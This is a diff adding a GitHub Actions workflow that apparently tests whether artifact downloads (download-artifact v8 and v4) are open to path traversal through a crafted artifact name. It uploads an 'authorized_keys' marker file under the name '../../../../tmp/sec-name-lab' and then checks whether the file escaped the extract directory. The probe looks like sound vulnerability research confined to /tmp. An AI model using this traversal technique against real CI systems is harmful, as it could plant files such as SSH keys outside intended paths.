@@ -1,0 +1,65 @@
+name: artifact-probe3-name-traversal
+on: [push]
+permissions: {}
+jobs:
+  upload-crafted:
+    runs-on: sec-research
+    permissions:
+      contents: read
+    steps:
+      - uses: actions/checkout@v4
+      - name: build crafted zips (clean entry names, traversal goes in artifact NAME)
+        run: |
+          set -x
+          rm -rf /tmp/sec-name-zips && mkdir -p /tmp/sec-name-zips/a /tmp/sec-name-zips/b
+          echo 'PWNED-via-artifact-NAME v8' > /tmp/sec-name-zips/a/authorized_keys
+          echo 'decoy' > /tmp/sec-name-zips/b/decoy.txt
+          cd /tmp/sec-name-zips/a && zip -q /tmp/nameA.zip authorized_keys
+          cd /tmp/sec-name-zips/b && zip -q /tmp/nameB.zip decoy.txt
+          python3 -c "import zipfile; print(zipfile.ZipFile('/tmp/nameA.zip').namelist()); print(zipfile.ZipFile('/tmp/nameB.zip').namelist())"
+      - name: upload artifact with traversal name
+        uses: ./.github/actions/upload-crafted
+        with:
+          name: ../../../../tmp/sec-name-lab
+          zip-path: /tmp/nameA.zip
+      - name: upload decoy artifact
+        uses: ./.github/actions/upload-crafted
+        with:
+          name: decoy-artifact
+          zip-path: /tmp/nameB.zip
+  download-v8:
+    needs: upload-crafted
+    runs-on: sec-research
+    steps:
+      - run: |
+          set -x
+          sudo rm -rf /tmp/sec-name-lab 2>/dev/null || rm -rf /tmp/sec-name-lab 2>/dev/null || true
+          rm -rf /tmp/sec-name-lab-victim && mkdir -p /tmp/sec-name-lab-victim/extract
+      - uses: actions/download-artifact@v8
+        with:
+          path: /tmp/sec-name-lab-victim/extract
+      - name: check escape
+        run: |
+          set -x
+          echo "=== victim extract tree:"
+          find /tmp/sec-name-lab-victim -type f 2>/dev/null
+          echo "=== escape target /tmp/sec-name-lab:"
+          ls -la /tmp/sec-name-lab/ 2>&1 || echo "NOT CREATED"
+          cat /tmp/sec-name-lab/authorized_keys 2>&1 || true
+  download-v4:
+    needs: upload-crafted
+    runs-on: sec-research
+    steps:
+      - run: |
+          set -x
+          rm -rf /tmp/sec-name-lab4 /tmp/sec-name-lab-victim4 && mkdir -p /tmp/sec-name-lab-victim4/extract
+      - uses: actions/download-artifact@v4
+        with:
+          path: /tmp/sec-name-lab-victim4/extract
+      - name: check escape v4
+        run: |
+          set -x
+          echo "=== victim extract tree v4:"
+          find /tmp/sec-name-lab-victim4 -type f 2>/dev/null
+          echo "=== escape target /tmp/sec-name-lab (shared, may exist from v8 job):"
+          ls -la /tmp/sec-name-lab/ 2>&1 || echo "NOT CREATED"
